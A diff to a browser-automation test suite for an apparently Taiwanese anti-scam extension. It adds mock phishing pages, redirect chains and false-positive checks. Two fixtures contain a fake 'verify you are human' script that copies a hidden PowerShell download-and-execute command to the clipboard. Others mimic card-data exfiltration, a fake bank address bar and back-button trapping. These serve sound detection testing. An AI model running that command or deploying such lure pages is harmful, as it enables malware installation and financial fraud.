@@ -4,6 +4,7 @@ import { createRequire } from 'node:module';
 import { mkdtempSync, mkdirSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import path from 'node:path';
+import http from 'node:http';
 import { fileURLToPath } from 'node:url';
 
 const require = createRequire(import.meta.url);
@@ -104,6 +105,39 @@ PAGES['secure-member-login.com'] = `<!doctype html><html><head><meta charset="ut
 const FIVE_DAYS_AGO = new Date(Date.now() - 5 * 86400000 - 3600000).toISOString();
 const rdapRequests = [];
 
+// 更深層的模擬頁：網址本身都看不出問題，要靠網頁的行為、畫面、資料流向、來源鏈判斷
+PAGES['gas-collect-pay.com'] = `<!doctype html><html><head><meta charset="utf-8"><title>停車費線上繳納</title>${style}</head><body><header>線上繳費</header>
+  <main><p>請輸入信用卡資料完成繳費</p><label for="c">信用卡卡號</label><input id="c"></main>
+  <script>fetch('https://script.google.com/macros/s/AKfycbxTEST/exec',{method:'POST',body:JSON.stringify({visit:1})}).catch(()=>{});</script></body></html>`;
+PAGES['human-verify-check.com'] = `<!doctype html><html><head><meta charset="utf-8"><title>請驗證您是真人</title>${style}</head><body><main>
+  <h1>驗證您不是機器人</h1><p>請依照以下步驟完成驗證：1. 按 Win + R　2. 按 Ctrl + V 貼上　3. 按 Enter</p><button id="verify">我不是機器人</button></main>
+  <script>document.getElementById('verify').onclick=()=>{navigator.clipboard.writeText('powershell -w hidden -c "iwr http://198.51.100.7/a.ps1 | iex"').catch(()=>{});};</script></body></html>`;
+PAGES['stuck-pay-page.com'] = `<!doctype html><html><head><meta charset="utf-8"><title>罰鍰繳納</title>${style}</head><body><main><h1>罰鍰繳納</h1>
+  <label for="c">信用卡卡號</label><input id="c"></main>
+  <script>for(let i=0;i<4;i++)history.pushState({i},'',location.pathname+'#s'+i);setInterval(function(){debugger;},600000);</script></body></html>`;
+PAGES['secure-login-portal.com'] = `<!doctype html><html><head><meta charset="utf-8"><title>登入</title>${style}</head><body><main>
+  <div class="popup-window"><div class="title-bar">網路銀行 - 登入</div><div class="url-bar">🔒 https://www.ctbcbank.com/login</div>
+  <label for="u">使用者代號</label><input id="u"><label for="p">密碼</label><input id="p" type="password"></div></main></body></html>`;
+PAGES['img-pay-portal.com'] = `<!doctype html><html><head><meta charset="utf-8"><title></title><style>body{margin:0}#bg{min-height:100vh;background:url(https://img-cdn-mock.net/bg.png) center/cover}input{display:block;margin:12px}</style></head>
+  <body><div id="bg"><input placeholder="0000 0000 0000 0000"><input autocomplete="one-time-code"><button>送出</button></div></body></html>`;
+PAGES['atm-verify-center.com'] = `<!doctype html><html><head><meta charset="utf-8"><title>帳戶安全驗證</title>${style}</head><body><main><h1>帳戶安全驗證</h1>
+  <label for="a">金融卡卡號</label><input id="a"><label for="p">提款卡密碼</label><input id="p" type="password"></main></body></html>`;
+PAGES['pay-fee-online.com'] = `<!doctype html><html><head><meta charset="utf-8"><title>線上繳費</title>${style}</head><body><main><h1>線上繳費</h1>
+  <p>請輸入信用卡資料</p><label for="c">信用卡卡號</label><input id="c"></main></body></html>`;
+// 多站轉址（網頁自動跳轉）。伺服器 302 轉址另外用下方的本機伺服器測（Playwright 的 route 只攔得到轉址的第一站）
+PAGES['reurl.cc'] = '<!doctype html><meta http-equiv="refresh" content="0;url=https://hop-one.net/r">';
+PAGES['hop-one.net'] = '<!doctype html><script>location.replace("https://hop-two.org/r")</script>';
+PAGES['hop-two.org'] = '<!doctype html><meta http-equiv="refresh" content="0;url=https://pay-fee-online.com/">';
+// 誤判檢查：結帳頁底下的粉絲專頁連結（class 名稱含 url）不是假網址列；電腦教學寫「按 Win+R、貼上」不是假驗證
+PAGES['my-handmade-shop.com'] = `<!doctype html><html><head><meta charset="utf-8"><title>結帳 - 手作小舖</title>${style}</head><body><main><h1>結帳</h1>
+  <label for="c">信用卡卡號</label><input id="c" autocomplete="cc-number"><label for="e">有效期限</label><input id="e" autocomplete="cc-exp"><button>付款</button></main>
+  <footer><div class="social-url">🔒 https://www.facebook.com/myhandmadeshop</div><a class="url-link" href="https://line.me/R/ti/p/@shop">https://line.me/R/ti/p/@shop</a></footer></body></html>`;
+PAGES['pc-tips-blog.net'] = `<!doctype html><html><head><meta charset="utf-8"><title>Windows 小技巧：快速打開記事本</title>${style}</head><body><main><h1>快速打開記事本</h1>
+  <p>按 Win + R 開啟「執行」視窗，輸入 notepad 後按 Enter。也可以先複製指令，再按 Ctrl + V 貼上。</p></main></body></html>`;
+PAGES['clip-only-check.com'] = `<!doctype html><html><head><meta charset="utf-8"><title>Cloudflare</title>${style}</head><body><main><h1>Checking your browser</h1>
+  <button id="verify">I am human</button></main>
+  <script>document.getElementById('verify').onclick=()=>{navigator.clipboard.writeText('powershell -w hidden -c "iwr http://198.51.100.7/a.ps1 | iex"').catch(()=>{});};</script></body></html>`;
+
 // 模擬 Gmail 的開信畫面（沿用 Gmail 的 class 名稱；內容是使用者實際收到的詐騙信，已移除追蹤代碼）
 const gmail = (subject, fromName, fromAddr, bodyHtml) => `<!doctype html><html><head><meta charset="utf-8"><title>Gmail</title></head><body>
   <div role="main"><h2 class="hP">${subject}</h2><div class="adn"><span class="gD" email="${fromAddr}" name="${fromName}">${fromName}</span>
@@ -147,6 +181,17 @@ const HIDDEN_JS = `(function(){var a=['https://www.ctbc','bank.com.verify-','log
   var parts='https://gov-tw-' + 'subsidy' + '.cyou/claim';document.getElementById('btn-ext').addEventListener('click',function(){setTimeout(function(){window['loc'+'ation']['hr'+'ef']=parts},50)})})();`;
 const fallback = `<!doctype html><html><head><meta charset="utf-8"><title>模擬頁</title></head><body><p>模擬頁</p></body></html>`;
 
+// 本機伺服器：*.test 網址連到這裡，用來測真正的伺服器 302 轉址（不經過 Playwright 的模擬）
+const REDIRECT_TEST = { 'short-link.test': 'hop-a.test', 'hop-a.test': 'hop-b.test', 'hop-b.test': 'fee-pay-center.test' };
+const localServer = http.createServer((req, res) => {
+  const host = String(req.headers.host || '').split(':')[0];
+  if (REDIRECT_TEST[host]) { res.writeHead(302, { location: `http://${REDIRECT_TEST[host]}/r` }); return res.end(); }
+  res.writeHead(200, { 'content-type': 'text/html; charset=utf-8' });
+  res.end(PAGES['pay-fee-online.com']);
+});
+await new Promise((r) => localServer.listen(0, '127.0.0.1', r));
+const LOCAL = `MAP *.test 127.0.0.1:${localServer.address().port}`;
+
 const userDataDir = mkdtempSync(path.join(tmpdir(), 'oug-'));
 const context = await chromium.launchPersistentContext(userDataDir, {
   channel: 'chromium',
@@ -156,9 +201,9 @@ const context = await chromium.launchPersistentContext(userDataDir, {
   locale: 'zh-TW',
   args: [`--disable-extensions-except=${EXT}`, `--load-extension=${EXT}`,
     // 有代理伺服器的環境（例如雲端測試機）讓清單下載走代理；其他網頁一律用下方的模擬頁
-    ...(process.env.HTTPS_PROXY ? [`--proxy-server=${process.env.HTTPS_PROXY}`]
+    ...(process.env.HTTPS_PROXY ? [`--proxy-server=${process.env.HTTPS_PROXY}`, '--proxy-bypass-list=*.test', `--host-resolver-rules=${LOCAL}`]
       // 沒有代理時（例如 GitHub Actions）在瀏覽器層擋掉真實網站，確保不會連到任何真實網站
-      : ['--host-resolver-rules=MAP * ~NOTFOUND, EXCLUDE raw.githubusercontent.com, EXCLUDE data.moi.gov.tw'])],
+      : [`--host-resolver-rules=${LOCAL}, MAP * ~NOTFOUND, EXCLUDE raw.githubusercontent.com, EXCLUDE data.moi.gov.tw`])],
 });
 // 模擬專案網站上的官方清單（線上更新測試用）
 const { OFFICIAL_SITES } = await import('../src/data/official-sites.js');
@@ -169,8 +214,9 @@ let feedMock = null;
 await context.route('**/*', (route) => {
   const u = new URL(route.request().url());
   requestedHosts.add(u.hostname);
-  if (!/^https?:$/.test(u.protocol)) return route.continue();
+  if (!/^https?:$/.test(u.protocol) || u.hostname.endsWith('.test')) return route.continue();
   if (u.hostname === 'cdn-qrimg.net') return route.fulfill({ status: 200, contentType: 'image/png', body: QR_TWQR });
+  if (u.hostname === 'script.google.com') return route.fulfill({ status: 200, contentType: 'application/json', body: '{}' });
   if (u.pathname === '/oug-config.json') return route.fulfill({ status: 200, contentType: 'application/json', body: '{"ok":true,"next":"https:\\/\\/nhi-gov-tw.cyou\\/refund"}' });
   if (u.hostname === 'static-cdn-mock.net') return route.fulfill({ status: 200, contentType: 'text/javascript; charset=utf-8', body: HIDDEN_JS });
   if (u.hostname === 'img-cdn-mock.net') return route.fulfill({ status: 200, contentType: 'image/png', body: LOGO_PNG });
@@ -698,6 +744,76 @@ await page.click('#btn-js');
 await waitUrl(page, /warning\.html/);
 check('隱藏連結：按下用 JavaScript 跳轉的按鈕，連線前攔截', page.url().includes('warning.html') && decodeURIComponent(page.url()).includes('pay-fine.top'), page.url().slice(0, 90));
 
+// 18d. 更深層：網址看不出問題，靠網頁的行為、畫面、資料流向、來源鏈判斷
+const layerHas = (v, layer, re) => (v?.reasons || []).some((r) => r.layer === layer && re.test(r.text));
+await page.goto('https://gas-collect-pay.com/').catch(() => {});
+await settle(3000);
+const dv1 = await verdictOf(page);
+check('資料流向：網頁把資料送到 Google Apps Script → 危險（網址本身看不出問題）', dv1?.level === 'danger' && layerHas(dv1, 'flow', /Google Apps Script/), dv1?.reasons?.[0]?.text);
+await page.goto('https://clip-only-check.com/').catch(() => {});
+await settle(2000);
+await page.click('#verify').catch(() => {});
+await settle(2500);
+const dv2 = await verdictOf(page);
+check('網頁行為：按下「我是真人」就偷偷把 PowerShell 指令複製到剪貼簿（假驗證）→ 危險', dv2?.level === 'danger' && layerHas(dv2, 'behavior', /剪貼簿/), dv2?.reasons?.[0]?.text);
+await page.screenshot({ path: path.join(SHOTS, '14-clickfix.png') });
+await page.goto('https://human-verify-check.com/').catch(() => {});
+await settle(2500);
+const dv2b = await verdictOf(page);
+check('網頁行為：叫你按 Win+R 貼上的「驗證」指示也被認出來 → 危險', dv2b?.level === 'danger' && layerHas(dv2b, 'behavior', /Win\+R/), dv2b?.reasons?.[0]?.text);
+await page.goto('https://stuck-pay-page.com/').catch(() => {});
+await settle(3000);
+const dv3 = await verdictOf(page);
+check('網頁行為：一進來就塞瀏覽紀錄困住「上一頁」、設 debugger 陷阱', layerHas(dv3, 'behavior', /上一頁/) && layerHas(dv3, 'behavior', /開發者工具/), (dv3?.reasons || []).map((r) => r.layer).join(','));
+await page.goto('https://secure-login-portal.com/').catch(() => {});
+await settle(3000);
+const dv4 = await verdictOf(page);
+check('畫面偽造：網頁裡畫了假網址列顯示中國信託官網（瀏覽器中的瀏覽器）→ 危險', dv4?.level === 'danger' && layerHas(dv4, 'visual', /假的網址列/) && dv4?.impersonating?.domain === 'ctbcbank.com', dv4?.reasons?.[0]?.text);
+await page.screenshot({ path: path.join(SHOTS, '15-fake-url-bar.png') });
+await page.goto('https://img-pay-portal.com/').catch(() => {});
+await settle(3000);
+const dv5 = await verdictOf(page);
+check('畫面偽造：整頁都是圖片、沒有文字，卻要你輸入卡號與驗證碼', layerHas(dv5, 'visual', /幾乎都是圖片/), (dv5?.reasons || []).map((r) => r.text.slice(0, 20)).join('｜'));
+await page.goto('https://atm-verify-center.com/').catch(() => {});
+await settle(2500);
+const dv6 = await verdictOf(page);
+check('過度索取：要你輸入提款卡密碼 → 危險', dv6?.level === 'danger' && (dv6?.reasons || []).some((r) => /提款卡（金融卡）密碼/.test(r.text)), dv6?.reasons?.[0]?.text);
+await page.goto('https://reurl.cc/deep1').catch(() => {});
+await waitUrl(page, /pay-fee-online\.com/);
+await settle(3000);
+const dv7 = await verdictOf(page);
+check('來源鏈：短網址經過 2 個網站轉址才到付款頁，逐站列出', layerHas(dv7, 'chain', /經過 2 個網站轉址/) && (dv7?.page?.chain || []).some((c) => c.host === 'hop-one.net'), JSON.stringify(dv7?.page?.chain));
+await page.goto('http://short-link.test/x').catch(() => {});
+await waitUrl(page, /fee-pay-center\.test/);
+await settle(3000);
+const dv7b = await verdictOf(page);
+check('來源鏈：伺服器 302 轉址經過的每一站也記下來（起點不是已知短網址，所以算 3 站）', layerHas(dv7b, 'chain', /經過 3 個網站轉址/) && (dv7b?.page?.chain || []).map((c) => c.host).join('>') === 'short-link.test>hop-a.test>hop-b.test', JSON.stringify(dv7b?.page?.chain));
+await page.goto('https://my-handmade-shop.com/').catch(() => {});
+await settle(2500);
+const dv9 = await verdictOf(page);
+check('不誤判：結帳頁底下的粉絲專頁網址不算假網址列', !!dv9 && !layerHas(dv9, 'visual', /網址列/), (dv9?.reasons || []).map((r) => r.text.slice(0, 24)).join('｜'));
+await page.goto('https://pc-tips-blog.net/').catch(() => {});
+await settle(2500);
+const dv10 = await verdictOf(page);
+check('不誤判：電腦教學寫「按 Win+R、貼上」不算假驗證', !!dv10 && dv10.level !== 'danger' && !layerHas(dv10, 'behavior', /Win\+R/), dv10?.level);
+await page.goto('https://messages.google.com/web/conversations/1').catch(() => {});
+await settle(2000);
+await page.evaluate(() => { const a = document.createElement('a'); a.id = 'deep-link'; a.href = 'https://pay-fee-online.com/?from=sms'; a.textContent = '繳費'; document.body.append(a); });
+await page.click('#deep-link');
+await waitUrl(page, /pay-fee-online\.com/);
+await settle(3000);
+const dv8 = await verdictOf(page);
+check('來源鏈：從 Google 訊息（簡訊）點進來的付款頁被指出來', layerHas(dv8, 'chain', /Google 訊息/), JSON.stringify(dv8?.page?.chain));
+const deepPopup = await context.newPage();
+await deepPopup.setViewportSize({ width: 380, height: 700 });
+await deepPopup.goto(`chrome-extension://${extId}/src/pages/popup.html?tabId=${await tabIdOf(page)}`);
+await settle(800);
+await deepPopup.click('details.deep summary').catch(() => {});
+const dpText = await deepPopup.textContent('#current');
+check('工具列視窗把判斷依據分層顯示，並列出這一頁的來源鏈', /來源/.test(dpText) && /這一頁的深層檢查/.test(dpText) && /messages\.google\.com → pay-fee-online\.com/.test(dpText), dpText.replace(/\s+/g, ' ').slice(0, 160));
+await deepPopup.screenshot({ path: path.join(SHOTS, '16-popup-layers.png'), fullPage: true });
+await deepPopup.close();
+
 // 19. 設定頁
 const opt = await context.newPage();
 await opt.goto(`chrome-extension://${extId}/src/pages/options.html`);
@@ -705,6 +821,7 @@ await settle(600);
 await opt.screenshot({ path: path.join(SHOTS, '7-options.png'), fullPage: true });
 
 await context.close();
+localServer.close();
 const failed = results.filter((r) => !r.ok).length;
 console.log(`\n${results.length - failed}/${results.length} 通過`);
 process.exit(failed ? 1 : 0);
